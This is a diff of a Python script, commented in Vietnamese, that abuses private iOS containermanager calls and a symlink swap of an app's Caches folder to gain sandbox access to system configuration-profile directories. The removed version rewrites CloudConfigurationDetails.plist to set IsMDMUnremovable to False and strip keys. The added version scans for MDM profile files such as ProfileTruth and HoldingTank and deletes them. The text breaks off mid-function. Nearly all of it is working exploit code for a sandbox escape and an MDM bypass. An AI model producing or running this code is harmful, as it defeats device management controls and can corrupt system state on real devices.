@@ -1,99 +1,43 @@
 #!/usr/bin/env python3
-# -*- coding: utf-8 -*-
-"""
-wqfiles_port.py v4 — sửa MDM qua worse_query (SystemGroup only).
-
-Sửa v4 so với v3:
-  1. BỎ code chết — mobile/Library chắc chắn không mở được từ a-Shell:
-     - MOBILE_LIBRARY_PATH, EXTERNAL_DIRS, STUB_SUFFIXES
-     - phase3_external(), remove_file()
-     - --try-mobile-library, --skip-external, --clean-external
-     → output không còn "không tồn tại/không grant được" linh tinh
-
-  2. THÊM bounded query (từ evenworse_query):
-     - container_query_get_single_result chạy trên thread riêng + timeout
-     - timeout 8s (đổi bằng --timeout; 0 = không giới hạn)
-     - timeout → bỏ flag, thử flag khác (không crash)
-     - nếu block → không free q (thread còn dùng), chấp nhận leak nhẹ
-     - process thoát sau khi script kết thúc → thread daemon chết theo
-
-Giữ nguyên từ v3:
-  A. _cleanup() an toàn — rename .wq-saved-<ts>, KHÔNG rmtree
-  B. _grant_opens_strict() — chỉ True khi open() thành công
-  C. Quản lý bộ nhớ native — c_void_p + free()
-
-Chỉ dùng trên thiết bị bạn sở hữu hợp pháp.
-"""
-
-import os, sys, ctypes, shutil, plistlib, argparse, threading, time
+# test_configprofiles_area.py (v2)
+# Quét + test ghi/xóa + xóa target (stub/MCM/ProfileTruth/HoldingTank/...) + respawn check
+import os, sys, ctypes, shutil, stat, plistlib, argparse, time
 
 GROUP_ID = "group.AsheKube.a-Shell"
 _APPNAME = None
 CACHES = None
 FLAGS = [("std", 0x0000008000000000), ("legacy", 0x0000008100000000)]
-
-DEFAULT_PLIST = (
-    "/private/var/containers/Shared/SystemGroup/"
-    "systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles/"
-    "CloudConfigurationDetails.plist"
-)
-
-KEEP_CC = {
-    "AutoAdvanceSetup": True,
-    "AwaitDeviceConfigured": False,
-    "CloudConfigurationUIComplete": True,
-    "ConfigurationWasApplied": True,
-    "IsCloudConfigurationMandatory": False,
-    "IsMandatory": False,
-    "IsMDMUnremovable": False,
-    "IsMultiUser": False,
-    "IsReturnToService": False,
-    "IsSupervised": False,
-    "PostSetupProfileWasInstalled": True,
-}
-UNREMOVABLE_KEY = "IsMDMUnremovable"
-CLOUD_KEY = "CloudConfiguration"
-
 TRACE = False
-_QUERY_TIMEOUT = 8    # giây; 0 = không giới hạn
 
-# ---------- FIX A: trạng thái Caches swap an toàn ----------
-_CACHES_SAVED_PATH = None
-_MARKER_NAME = ".wq_caches_swap_marker"
+ROOT = "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles"
+EXTRA_ROOTS = [
+    "/private/var/mobile/Library/ConfigurationProfiles",
+    "/private/var/mobile/Library/Managed Preferences",
+    "/private/var/db/ConfigurationProfiles",
+]
 
-def _marker_path():
-    if not CACHES:
-        return None
-    return os.path.join(os.path.dirname(CACHES), _MARKER_NAME)
+TARGET_EXACT = {
+    "mcsettingsevents.plist",
+    "payloadmanifest.plist",
+    "payloaddependency.plist",
+    "profiletruth.plist",
+    "mcmeta.plist",
+    "usersettings.plist",
+    "namespacedusersettings.plist",
+}
+TARGET_PREFIX = (
+    "holdingtankmanifest",
+    "namespacedusersettings",
+)
+KEEP_CLOUD = "cloudconfigurationdetails.plist"
 
-def _find_saved_caches():
-    if not CACHES:
-        return None
-    parent = os.path.dirname(CACHES)
-    base = os.path.basename(CACHES)
-    try:
-        for name in sorted(os.listdir(parent)):
-            if name.startswith(base + ".wq-saved-"):
-                full = os.path.join(parent, name)
-                if os.path.isdir(full) and not os.path.islink(full):
-                    return full
-    except OSError:
-        pass
-    return None
-
-def trace(msg):
-    if TRACE:
-        print(f"[TRACE] {msg}", flush=True)
-
-def action(msg):
-    print(f"[ACTION] {msg}", flush=True)
+def p(*a): print(*a, flush=True)
 
 _cm = _xpc = _sb = _libc = None
 
 def _load():
     global _cm, _xpc, _sb, _libc
-    if _cm is not None:
-        return
+    if _cm is not None: return
     _cm = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
     _xpc = ctypes.CDLL("/usr/lib/system/libxpc.dylib")
     _sb = ctypes.CDLL("/usr/lib/system/libsystem_sandbox.dylib")
@@ -113,62 +57,42 @@ def _load():
     _cm.container_query_get_single_result.argtypes = [ctypes.c_void_p]
     _cm.container_query_free.restype = None
     _cm.container_query_free.argtypes = [ctypes.c_void_p]
-
-    # FIX C
     _cm.container_copy_sandbox_token.restype = ctypes.c_void_p
     _cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p]
     if hasattr(_cm, "container_copy_path"):
         _cm.container_copy_path.restype = ctypes.c_void_p
         _cm.container_copy_path.argtypes = [ctypes.c_void_p]
-
     _xpc.xpc_string_create.restype = ctypes.c_void_p
     _xpc.xpc_string_create.argtypes = [ctypes.c_char_p]
-
     _sb.sandbox_extension_consume.restype = ctypes.c_int64
     _sb.sandbox_extension_consume.argtypes = [ctypes.c_char_p]
     _sb.sandbox_extension_release.restype = ctypes.c_int
     _sb.sandbox_extension_release.argtypes = [ctypes.c_int64]
-
     _libc.free.restype = None
     _libc.free.argtypes = [ctypes.c_void_p]
 
-def _copy_token_bytes(result):
-    if _cm is None or _libc is None:
-        return None
-    tok_ptr = _cm.container_copy_sandbox_token(result)
-    if not tok_ptr:
-        return None
-    try:
-        return ctypes.string_at(tok_ptr)
-    finally:
-        _libc.free(tok_ptr)
+def _copy_tok(r):
+    ptr = _cm.container_copy_sandbox_token(r)
+    if not ptr: return None
+    try: return ctypes.string_at(ptr)
+    finally: _libc.free(ptr)
 
-def _copy_path_bytes(result):
-    if not hasattr(_cm, "container_copy_path") or _libc is None:
-        return None
-    p_ptr = _cm.container_copy_path(result)
-    if not p_ptr:
-        return None
-    try:
-        return ctypes.string_at(p_ptr)
-    finally:
-        _libc.free(p_ptr)
+def _copy_path(r):
+    if not hasattr(_cm, "container_copy_path"): return None
+    ptr = _cm.container_copy_path(r)
+    if not ptr: return None
+    try: return ctypes.string_at(ptr)
+    finally: _libc.free(ptr)
 
 def resolve_appname():
     global _APPNAME, CACHES
-    if _APPNAME is not None:
-        return _APPNAME
+    if _APPNAME is not None: return _APPNAME
     _load()
-    if not hasattr(_cm, "container_copy_path"):
-        return None
     for fl in (0x0000008000000000, 0x0000008100000000, 0):
         q = _cm.container_query_create()
-        if not q:
-            continue
+        if not q: continue
         ident = _xpc.xpc_string_create(GROUP_ID.encode())
-        if not ident:
-            _cm.container_query_free(q)
-            continue
+        if not ident: _cm.container_query_free(q); continue
         try:
             _cm.container_query_set_class(q, 7)
             _cm.container_query_set_group_identifiers(q, ident)
@@ -176,660 +100,350 @@ def resolve_appname():
             _cm.container_query_operation_set_flags(q, fl)
             r = _cm.container_query_get_single_result(q)
             if r:
-                p = _copy_path_bytes(r)
-                if p:
-                    path = p.decode()
-                    if path.startswith("/var/"):
-                        path = "/private" + path
+                pth = _copy_path(r)
+                if pth:
+                    path = pth.decode()
+                    if path.startswith("/var/"): path = "/private" + path
                     _APPNAME = path
                     CACHES = f"{_APPNAME}/Library/Caches"
-                    trace(f"resolved AppGroup path: {_APPNAME} (fl=0x{fl:x})")
                     return _APPNAME
-        finally:
-            _cm.container_query_free(q)
-    trace("cannot resolve AppGroup")
+        finally: _cm.container_query_free(q)
     return None
 
-# ============================================================
-# FIX A: _cleanup + _prepare_swap
-# ============================================================
-
 def _cleanup():
-    global _CACHES_SAVED_PATH
-    if not CACHES:
-        return
+    if not CACHES: return
     try:
-        if os.path.islink(CACHES):
-            os.unlink(CACHES)
-            trace(f"cleanup: unlinked symlink {CACHES}")
-    except OSError as e:
-        trace(f"cleanup unlink: {e}")
-    saved = _CACHES_SAVED_PATH or _find_saved_caches()
-    if saved and os.path.isdir(saved):
-        try:
-            if not os.path.lexists(CACHES):
-                os.rename(saved, CACHES)
-                trace(f"cleanup: restored {saved} -> {CACHES}")
-                _CACHES_SAVED_PATH = None
-        except OSError as e:
-            trace(f"cleanup restore: {e}")
-    marker = _marker_path()
-    try:
-        if marker and os.path.exists(marker) and not os.path.islink(CACHES):
-            os.unlink(marker)
-    except OSError:
-        pass
-
-def _prepare_swap(target):
-    global _CACHES_SAVED_PATH
-    _cleanup()
-    try:
-        os.makedirs(os.path.dirname(CACHES), exist_ok=True)
-    except OSError:
-        return False
-    if os.path.isdir(CACHES) and not os.path.islink(CACHES):
-        ts = int(time.time() * 1000)
-        saved = f"{CACHES}.wq-saved-{ts}"
-        try:
-            os.rename(CACHES, saved)
-            _CACHES_SAVED_PATH = saved
-            marker = _marker_path()
-            try:
-                with open(marker, "w") as f:
-                    f.write(saved)
-            except OSError:
-                pass
-            trace(f"prepare: moved real Caches -> {saved}")
-        except OSError as e:
-            trace(f"prepare: rename fail {e}")
-            return False
-    try:
-        os.symlink(target, CACHES)
-        trace(f"prepare: symlink {CACHES} -> {target}")
-        return True
-    except OSError as e:
-        trace(f"prepare: symlink fail {e}")
-        if _CACHES_SAVED_PATH and os.path.isdir(_CACHES_SAVED_PATH):
-            try:
-                os.rename(_CACHES_SAVED_PATH, CACHES)
-                _CACHES_SAVED_PATH = None
-            except OSError:
-                pass
-        return False
-
-# ============================================================
-# FIX B: _grant_opens_strict
-# ============================================================
-
-def _grant_opens_strict(path):
-    try:
-        fd = os.open(path, os.O_RDONLY)
-        os.close(fd)
-        trace(f"_grant_opens_strict: OK {path}")
-        return True
-    except PermissionError as e:
-        trace(f"_grant_opens_strict: PERM errno={e.errno} {path}")
-        return False
-    except FileNotFoundError:
-        trace(f"_grant_opens_strict: ENOENT {path}")
-        return False
-    except OSError as e:
-        trace(f"_grant_opens_strict: OSError {e} {path}")
-        return False
-
-# ============================================================
-# NEW v4: bounded query (từ evenworse_query)
-# ============================================================
-
-def _query_bounded(q, timeout):
-    """container_query_get_single_result với timeout.
-    Return (result, blocked):
-      - blocked=True: query treo >timeout, result=None
-      - blocked=False: query xong (result có thể NULL)
-    """
-    if timeout <= 0:
-        return _cm.container_query_get_single_result(q), False
-    result = [None]
-    done = threading.Event()
-    def worker():
-        try:
-            result[0] = _cm.container_query_get_single_result(q)
-        except Exception as e:
-            trace(f"query worker exception: {e}")
-        finally:
-            done.set()
-    t = threading.Thread(target=worker, daemon=True, name="wq-query")
-    t.start()
-    if not done.wait(timeout):
-        return None, True
-    return result[0], False
-
-# ============================================================
-# grant với bounded query
-# ============================================================
+        if os.path.islink(CACHES): os.unlink(CACHES)
+    except OSError: pass
 
 def grant(path):
-    trace(f"grant start: {path}")
-    if resolve_appname() is None:
-        trace("grant: no AppGroup")
-        return None
+    if resolve_appname() is None: return None
     _load()
     path = os.path.abspath(path)
-    if path.startswith("/var/"):
-        path = "/private" + path
-    if not os.path.isdir(_APPNAME):
-        trace(f"AppGroup path not dir: {_APPNAME}")
-        return None
-
-    for _name, fl in FLAGS:
-        if not _prepare_swap(path):
-            continue
+    if path.startswith("/var/"): path = "/private" + path
+    for name, fl in FLAGS:
+        try:
+            _cleanup()
+            os.makedirs(os.path.dirname(CACHES), exist_ok=True)
+            os.symlink(path, CACHES)
+        except OSError: continue
         q = _cm.container_query_create()
-        if not q:
-            _cleanup()
-            continue
+        if not q: _cleanup(); continue
         ident = _xpc.xpc_string_create(GROUP_ID.encode())
-        if not ident:
-            _cm.container_query_free(q)
-            _cleanup()
-            continue
-
-        skip_free = False
+        if not ident: _cm.container_query_free(q); _cleanup(); continue
         try:
             _cm.container_query_set_class(q, 7)
             _cm.container_query_set_group_identifiers(q, ident)
             _cm.container_query_operation_set_part(q, 3)
             _cm.container_query_operation_set_flags(q, fl)
-
-            r, blocked = _query_bounded(q, _QUERY_TIMEOUT)
-            if blocked:
-                skip_free = True
-                trace(f"grant: query blocked >{_QUERY_TIMEOUT}s fl=0x{fl:x}")
-                continue
-            if not r:
-                trace(f"grant: no result fl=0x{fl:x}")
-                continue
-            tok = _copy_token_bytes(r)
-            if not tok:
-                trace(f"grant: no token fl=0x{fl:x}")
-                continue
+            r = _cm.container_query_get_single_result(q)
+            if not r: continue
+            tok = _copy_tok(r)
+            if not tok: continue
             h = _sb.sandbox_extension_consume(tok)
-            if h < 0:
-                trace(f"grant: consume h={h} fl=0x{fl:x}")
-                continue
-            if _grant_opens_strict(path):
-                trace(f"grant OK: h={h} fl=0x{fl:x}")
+            if h < 0: continue
+            try:
+                fd = os.open(path, os.O_RDONLY); os.close(fd)
                 return h
-            trace(f"grant: token fl=0x{fl:x} KHÔNG mở được {path}")
-            _sb.sandbox_extension_release(h)
+            except OSError:
+                _sb.sandbox_extension_release(h)
+                continue
         finally:
-            if not skip_free:
-                _cm.container_query_free(q)
+            _cm.container_query_free(q)
             _cleanup()
-    trace(f"grant FAIL: {path} (đã thử {len(FLAGS)} flags)")
     return None
 
 def release(h):
-    if h and h >= 0:
-        _sb.sandbox_extension_release(h)
+    if h and h >= 0: _sb.sandbox_extension_release(h)
 
-def read_bytes(path):
-    trace(f"read_bytes: {path}")
-    parent = os.path.dirname(os.path.abspath(path))
-    h = grant(parent)
-    if h is None:
-        raise PermissionError(f"cannot grant sandbox for {parent}")
-    try:
-        with open(path, "rb") as f:
-            data = f.read()
-        trace(f"read_bytes OK: {path} -> {len(data)} bytes")
-        return data
-    finally:
-        release(h)
+def is_target(name, include_cloud=False):
+    low = name.lower()
+    if "stub" in low:
+        return True
+    if low in TARGET_EXACT:
+        return True
+    if any(low.startswith(pref) for pref in TARGET_PREFIX):
+        return True
+    if include_cloud and low == KEEP_CLOUD:
+        return True
+    return False
 
-def atomic_write_bytes(path, data):
-    trace(f"atomic_write: {path} ({len(data)} bytes)")
-    parent = os.path.dirname(os.path.abspath(path))
-    h = grant(parent)
-    if h is None:
-        raise PermissionError(f"cannot grant sandbox for {parent}")
-    base = os.path.basename(path)
-    tmp = os.path.join(parent, f".{base}.tmp.{os.getpid()}")
-    try:
-        with open(tmp, "wb") as f:
-            f.write(data)
-            try:
-                f.flush()
-                os.fsync(f.fileno())
-            except OSError:
-                pass
-        os.replace(tmp, path)
-        trace(f"atomic_write OK: {path}")
-        return len(data)
-    finally:
-        try:
-            if os.path.exists(tmp):
-                os.unlink(tmp)
-        except OSError:
-            pass
-        release(h)
-
-def write_bytes(path, data):
-    return atomic_write_bytes(path, data)
-
-def path_exists(path):
-    trace(f"path_exists: {path}")
-    parent = os.path.dirname(os.path.abspath(path))
-    h = grant(parent)
-    if h is None:
-        trace(f"path_exists: cannot grant {parent}")
-        return False
-    try:
-        try:
-            os.stat(path)
-            trace(f"path_exists {path} -> True")
-            return True
-        except FileNotFoundError:
-            trace(f"path_exists {path} -> False (ENOENT)")
-            return False
-        except PermissionError as e:
-            trace(f"path_exists {path} -> False (PERM errno={e.errno})")
-            return False
-        except OSError as e:
-            trace(f"path_exists {path} -> False (OSError {e})")
-            return False
-    finally:
-        release(h)
-
-def list_dir(path):
-    trace(f"list_dir: {path}")
+def scan_tree(path, depth, max_depth, files, stats):
+    if depth > max_depth: return
     h = grant(path)
     if h is None:
-        raise PermissionError(f"cannot grant sandbox for {path}")
+        stats["errors"] += 1
+        return
     try:
-        out = []
-        for name in sorted(os.listdir(path)):
-            fp = os.path.join(path, name)
-            try:
-                st = os.lstat(fp)
-                if os.path.isdir(fp) and not os.path.islink(fp):
-                    kind = "d"
-                elif os.path.islink(fp):
-                    kind = "l"
-                else:
-                    kind = "-"
-                out.append((name, kind, st.st_size))
-            except OSError:
-                out.append((name, "?", 0))
-        trace(f"list_dir OK: {path} -> {len(out)} items")
-        return out
+        entries = sorted(os.listdir(path))
+    except OSError:
+        stats["errors"] += 1
+        return
     finally:
         release(h)
 
-def detect_fmt(raw):
-    return plistlib.FMT_BINARY if raw.startswith(b"bplist00") else plistlib.FMT_XML
+    stats["dirs"] += 1
+    ind = "  " * depth
+    p(f"{ind}[{depth}] {os.path.basename(path)}/  ({len(entries)} items)")
 
-def collect_key(obj, key, path="", out=None):
-    if out is None:
-        out = []
-    if isinstance(obj, dict):
-        for k, v in obj.items():
-            p = f"{path}.{k}" if path else k
-            if k == key:
-                out.append((p, v))
-            collect_key(v, key, p, out)
-    elif isinstance(obj, list):
-        for i, it in enumerate(obj):
-            collect_key(it, key, f"{path}[{i}]", out)
-    return out
+    for name in entries:
+        fp = os.path.join(path, name)
+        try: st = os.lstat(fp)
+        except OSError: continue
 
-def force_false_paths(obj, key, found, path=""):
-    if isinstance(obj, dict):
-        for k, v in obj.items():
-            p = f"{path}.{k}" if path else k
-            if k == key:
-                if v is not False:
-                    found.append((p, v))
-                    obj[k] = False
-            else:
-                force_false_paths(v, key, found, p)
-    elif isinstance(obj, list):
-        for i, it in enumerate(obj):
-            force_false_paths(it, key, found, f"{path}[{i}]")
-    return found
+        if stat.S_ISDIR(st.st_mode) and not stat.S_ISLNK(st.st_mode):
+            if "stub" in name.lower():
+                stats["stubs"] += 1
+                files.append({
+                    "path": fp, "name": name, "ext": ".stub_dir",
+                    "size": 0, "uid": st.st_uid,
+                    "mode": oct(st.st_mode & 0o7777),
+                    "is_dir": True,
+                })
+                p(f"{ind}  [DIR-STUB] {name}/  (uid={st.st_uid})")
+            scan_tree(fp, depth + 1, max_depth, files, stats)
 
-def find_target_dicts(root):
-    targets = []
-    if not isinstance(root, dict):
-        return targets
-    cc = root.get(CLOUD_KEY)
-    if isinstance(cc, dict) and any(k in cc for k in KEEP_CC):
-        targets.append((cc, f".{CLOUD_KEY}"))
-    if any(k in root for k in KEEP_CC):
-        targets.append((root, "(root)"))
-    return targets
+        elif stat.S_ISREG(st.st_mode):
+            stats["files"] += 1
+            ext = os.path.splitext(name)[1].lower()
+            if ext == ".stub" or "stub" in name.lower():
+                stats["stubs"] += 1
+            files.append({
+                "path": fp, "name": name, "ext": ext,
+                "size": st.st_size, "uid": st.st_uid,
+                "mode": oct(st.st_mode & 0o7777),
+                "is_dir": False,
+            })
+            flag = " ← STUB!" if (ext == ".stub" or "stub" in name.lower()) else ""
+            p(f"{ind}  {name}  ({st.st_size} B, uid={st.st_uid}){flag}")
 
-def whitelist_dict(d, keep_map):
-    removed, added, changed = [], [], []
-    for k in list(d.keys()):
-        if k not in keep_map:
-            removed.append(k)
-            del d[k]
-    for k, v in keep_map.items():
-        if k not in d:
-            d[k] = v
-            added.append(k)
-        elif d[k] != v:
-            changed.append((k, d[k], v))
-            d[k] = v
-    return removed, added, changed
+def delete_path(entry):
+    path = entry["path"]
+    is_dir = entry.get("is_dir", False) or os.path.isdir(path)
+    parent = os.path.dirname(path)
+    h = grant(parent)
+    if h is None:
+        return False, "no_grant"
+    try:
+        if not os.path.exists(path):
+            return True, "already_gone"
+        if is_dir and not os.path.islink(path):
+            shutil.rmtree(path)
+        else:
+            os.unlink(path)
+        return True, "deleted"
+    except PermissionError as e:
+        return False, f"EPERM errno={e.errno}"
+    except OSError as e:
+        return False, f"OSError: {e}"
+    finally:
+        release(h)
 
-def verify_unremovable(root):
-    positions = collect_key(root, UNREMOVABLE_KEY)
-    bad = [(p, v) for p, v in positions if v is not False]
-    cc = root.get(CLOUD_KEY)
-    cc_present = isinstance(cc, dict)
-    cc_val = cc.get(UNREMOVABLE_KEY) if cc_present else None
-    reasons = []
-    if bad:
-        reasons.append(f"{len(bad)} vị trí {UNREMOVABLE_KEY} != False")
-    if cc_present and cc_val is not False:
-        reasons.append(f"{CLOUD_KEY}.{UNREMOVABLE_KEY} != False (={cc_val!r})")
-    if not positions and not cc_present:
-        reasons.append(f"không tìm thấy {UNREMOVABLE_KEY} hay {CLOUD_KEY}")
-    return (not reasons), {
-        "positions": positions, "bad": bad,
-        "cc_present": cc_present, "cc_value": cc_val, "reasons": reasons,
-    }
+def check_exists(path):
+    parent = os.path.dirname(path)
+    h = grant(parent)
+    if h is None:
+        return None
+    try:
+        return os.path.exists(path)
+    finally:
+        release(h)
 
-def verify_whitelist(root):
-    reasons = []
-    targets = find_target_dicts(root)
-    if not targets:
-        return False, {"reasons": ["không tìm thấy dict target"], "targets": []}
-    reports = []
-    for d, label in targets:
-        extra = [k for k in d.keys() if k not in KEEP_CC]
-        missing = [k for k in KEEP_CC if k not in d]
-        wrong = [(k, d[k], KEEP_CC[k]) for k in KEEP_CC if k in d and d[k] != KEEP_CC[k]]
-        if extra:
-            reasons.append(f"{label}: còn key lạ {extra}")
-        if missing:
-            reasons.append(f"{label}: thiếu key {missing}")
-        if wrong:
-            reasons.append(f"{label}: sai giá trị {wrong}")
-        reports.append({
-            "label": label, "keys": list(d.keys()),
-            "extra": extra, "missing": missing, "wrong": wrong,
-        })
-    return (not reasons), {"reasons": reasons, "targets": reports}
-
-def phase1_set_unremovable(path, raw, root, dry_run=False):
-    print("\n" + "=" * 60)
-    print("[PHASE 1] Đặt IsMDMUnremovable = False và LƯU NGAY")
-    print("=" * 60)
-    action(f"PHASE 1 bắt đầu: {path}")
-    before = collect_key(root, UNREMOVABLE_KEY)
-    print(f"[*] {UNREMOVABLE_KEY} trước: {len(before)} vị trí")
-    for p, v in before:
-        print(f"      {p} = {v!r}")
-
-    changed_paths = []
-    force_false_paths(root, UNREMOVABLE_KEY, changed_paths)
-    any_change = False
-    for p, old in changed_paths:
-        action(f"Set {UNREMOVABLE_KEY}=False tại {p} (cũ={old!r})")
-        any_change = True
-
-    cc = root.get(CLOUD_KEY)
-    cc_created = False
-    if not isinstance(cc, dict):
-        root[CLOUD_KEY] = {UNREMOVABLE_KEY: False}
-        cc_created = True
-        any_change = True
-        action(f"Tạo {CLOUD_KEY} với {UNREMOVABLE_KEY}=False")
-    else:
-        if UNREMOVABLE_KEY not in cc:
-            cc[UNREMOVABLE_KEY] = False
-            any_change = True
-            action(f"Thêm {CLOUD_KEY}.{UNREMOVABLE_KEY}=False")
-
-    if not any_change:
-        action("Phase 1: không có thay đổi (đã đúng sẵn)")
-
-    wrote = 0
-    root_after = root
-    raw_after = raw
-    if any_change and not dry_run:
-        out = plistlib.dumps(root, fmt=detect_fmt(raw))
-        action(f"Ghi Phase 1: {len(out)} bytes → {path}")
-        wrote = write_bytes(path, out)
-        raw_after = read_bytes(path)
-        root_after = plistlib.loads(raw_after)
-        action(f"Đọc lại Phase 1: {len(raw_after)} bytes, parse OK")
-    elif any_change and dry_run:
-        out = plistlib.dumps(root, fmt=detect_fmt(raw))
-        action(f"DRY-RUN Phase 1: sẽ ghi {len(out)} bytes")
-
-    ok_un, info_un = verify_unremovable(root_after)
-    print(f"[*] {UNREMOVABLE_KEY} sau: {len(info_un['positions'])} vị trí")
-    for p, v in info_un["positions"]:
-        print(f"      {p} = {v!r}")
-    if ok_un:
-        print("[PHASE 1 SUCCESS] IsMDMUnremovable=False verify PASS.")
-        st = "SUCCESS"
-    else:
-        print(f"[PHASE 1 FAILED] {info_un['reasons']}")
-        st = "FAILED"
-    return {
-        "status": st, "changed": [p for p, _ in changed_paths],
-        "wrote": wrote, "cc_created": cc_created, "verify": info_un,
-        "root_after": root_after, "raw_after": raw_after,
-    }
-
-def phase2_whitelist(path, root, raw_current, dry_run=False):
-    print("\n" + "=" * 60)
-    print("[PHASE 2] WHITELIST STRICT CloudConfigurationDetails.plist")
-    print("=" * 60)
-    action(f"PHASE 2 bắt đầu: {path}")
-    print("[*] Key được giữ + giá trị cố định:")
-    for k, v in KEEP_CC.items():
-        print(f"      {k} = {v!r}")
-
-    targets = find_target_dicts(root)
-    if not targets:
-        print("[!] Không tìm thấy dict target.")
-        return {"status": "FAILED", "reason": "no_target", "verify": None}
-
-    print(f"\n[*] Tìm thấy {len(targets)} dict target:")
-    total_removed, total_added, total_changed = {}, {}, {}
-    for d, label in targets:
-        print(f"\n  --- {label} ({len(d)} key hiện có) ---")
-        print(f"      key hiện có: {list(d.keys())}")
-        removed, added, changed = whitelist_dict(d, KEEP_CC)
-        total_removed[label] = removed
-        total_added[label] = added
-        total_changed[label] = changed
-
-        action(f"Whitelist {label}: xoá {len(removed)} key")
-        for k in removed:
-            action(f"  xoá key {label}.{k}")
-        if added:
-            action(f"Whitelist {label}: thêm {len(added)} key")
-            for k in added:
-                action(f"  thêm key {label}.{k} = {KEEP_CC[k]!r}")
-        if changed:
-            action(f"Whitelist {label}: sửa {len(changed)} giá trị")
-            for k, old, new in changed:
-                action(f"  sửa {label}.{k}: {old!r} → {new!r}")
-
-    wrote = 0
-    root_after = root
-    if not dry_run:
-        out = plistlib.dumps(root, fmt=detect_fmt(raw_current))
-        action(f"Ghi Phase 2: {len(out)} bytes → {path}")
-        wrote = write_bytes(path, out)
-        raw2 = read_bytes(path)
-        root_after = plistlib.loads(raw2)
-        action(f"Đọc lại Phase 2: {len(raw2)} bytes")
-    else:
-        action("DRY-RUN Phase 2: không ghi")
-
-    ok_wl, info_wl = verify_whitelist(root_after)
-    ok_un, info_un = verify_unremovable(root_after)
-    print(f"\n[*] Verify whitelist: {'PASS' if ok_wl else 'FAIL'}")
-    for r in info_wl["reasons"]:
-        print(f"      ! {r}")
-    for t in info_wl["targets"]:
-        print(f"      {t['label']}: keys={t['keys']}")
-    print(f"[*] Verify IsMDMUnremovable: {'PASS' if ok_un else 'FAIL'} "
-          f"value={info_un['cc_value']!r}")
-
-    if ok_wl and ok_un:
-        print(f"\n[SUCCESS] Phase 2 PASS: {path}")
-        st = "SUCCESS"
-    else:
-        print(f"\n[PARTIAL] Phase 2 đã ghi nhưng verify chưa PASS: {path}")
-        st = "PARTIAL"
-    return {
-        "status": st, "wrote": wrote,
-        "removed_by_target": total_removed,
-        "added_by_target": total_added,
-        "changed_by_target": total_changed,
-        "verify_whitelist": info_wl,
-        "verify_unremovable": info_un,
-    }
-
-def process(path, dry_run=False, verify_only=False,
-            phase1_only=False, phase2_only=False, plan_only=False):
-    print(f"\n{'#' * 60}")
-    print(f"[*] FILE: {path}")
-    print(f"{'#' * 60}")
-    action(f"Bắt đầu xử lý file: {path}")
-
-    if not path_exists(path):
-        print(f"[!] Không tồn tại/không truy cập: {path}")
-        return {"status": "FAILED", "reason": "not_found"}
+def test_write_delete(dirpath, filename):
+    tmp = os.path.join(dirpath, f".wq_test_{os.getpid()}_{filename}")
+    results = {}
+    try:
+        with open(tmp, "wb") as f:
+            f.write(b"wqfiles_port test write\n")
+        results["write"] = "OK"
+    except PermissionError as e:
+        results["write"] = f"DENIED errno={e.errno}"
+        return results
+    except OSError as e:
+        results["write"] = f"ERR {e}"
+        return results
 
     try:
-        raw = read_bytes(path)
-        root = plistlib.loads(raw)
-    except Exception as e:
-        print(f"[!] Lỗi đọc/parse: {e}")
-        return {"status": "FAILED", "reason": f"read_parse: {e}"}
+        with open(tmp, "rb") as f:
+            data = f.read()
+        results["read_back"] = f"OK ({len(data)} B)"
+    except OSError as e:
+        results["read_back"] = f"ERR {e}"
 
-    print(f"[+] Đọc {len(raw)} bytes, parse OK "
-          f"({'binary' if raw.startswith(b'bplist00') else 'xml'})")
-    if not isinstance(root, dict):
-        print("[!] Root không phải dict — dừng.")
-        return {"status": "FAILED", "reason": "root_not_dict"}
+    try:
+        os.unlink(tmp)
+        results["delete"] = "OK"
+    except PermissionError as e:
+        results["delete"] = f"DENIED errno={e.errno}"
+        try: os.unlink(tmp)
+        except: pass
+    except OSError as e:
+        results["delete"] = f"ERR {e}"
+    return results
 
-    if verify_only:
-        ok_un, info_un = verify_unremovable(root)
-        ok_wl, info_wl = verify_whitelist(root)
-        print(f"[*] verify-only:")
-        print(f"    IsMDMUnremovable: {'PASS' if ok_un else 'FAIL'} "
-              f"value={info_un['cc_value']!r}")
-        print(f"    Whitelist: {'PASS' if ok_wl else 'FAIL'}")
-        for r in info_wl["reasons"]:
-            print(f"      ! {r}")
-        return {
-            "status": "SUCCESS" if (ok_un and ok_wl) else "PARTIAL",
-            "verify_unremovable": info_un, "verify_whitelist": info_wl,
-            "verify_only": True,
-        }
+def test_modify_existing(path):
+    results = {}
+    h = grant(os.path.dirname(path))
+    if h is None:
+        return {"error": "no grant"}
+    try:
+        try:
+            with open(path, "rb") as f: data = f.read()
+            results["read"] = f"OK {len(data)} B"
+        except Exception as e:
+            results["read"] = f"ERR {e}"
+            return results
 
-    if plan_only:
-        targets = find_target_dicts(root)
-        print(f"[PLAN] target dicts: {[label for _, label in targets]}")
-        for d, label in targets:
-            keys = list(d.keys())
-            extra = [k for k in keys if k not in KEEP_CC]
-            print(f"  {label}: {len(keys)} key hiện có, "
-                  f"{len(extra)} sẽ bị xoá, "
-                  f"{len([k for k in KEEP_CC if k not in d])} key sẽ tạo thêm")
-            print(f"  sẽ xoá: {extra[:30]}")
-            if len(extra) > 30:
-                print(f"  ... và {len(extra) - 30} key khác")
-        return {"status": "SUCCESS", "plan_only": True}
+        tmp = path + f".wq_test_{os.getpid()}"
+        try:
+            with open(tmp, "wb") as f: f.write(data)
+            results["write_new_file"] = "OK"
+            os.unlink(tmp)
+            results["delete_new_file"] = "OK"
+        except PermissionError as e:
+            results["write_new_file"] = f"DENIED errno={e.errno}"
+        except OSError as e:
+            results["write_new_file"] = f"ERR {e}"
 
-    p1 = None
-    if not phase2_only:
-        p1 = phase1_set_unremovable(path, raw, root, dry_run=dry_run)
-        if p1["status"] != "SUCCESS":
-            print("[*] Phase 1 chưa đạt — dừng.")
-            return {"status": "FAILED", "phase1": p1, "reason": "phase1_failed"}
-        root = p1["root_after"]
-        raw = p1["raw_after"]
-
-    if phase1_only:
-        print("\n[*] --phase1-only: dừng sau Phase 1.")
-        return {"status": "SUCCESS", "phase1": p1, "phase1_only": True}
-
-    p2 = phase2_whitelist(path, root, raw, dry_run=dry_run)
-    if p2["status"] == "FAILED":
-        return {"status": "FAILED", "phase1": p1, "phase2": p2, "reason": "phase2_failed"}
-
-    status = "SUCCESS" if p2["status"] == "SUCCESS" else "PARTIAL"
-    return {"status": status, "phase1": p1, "phase2": p2}
+        try:
+            fd = os.open(path, os.O_RDWR)
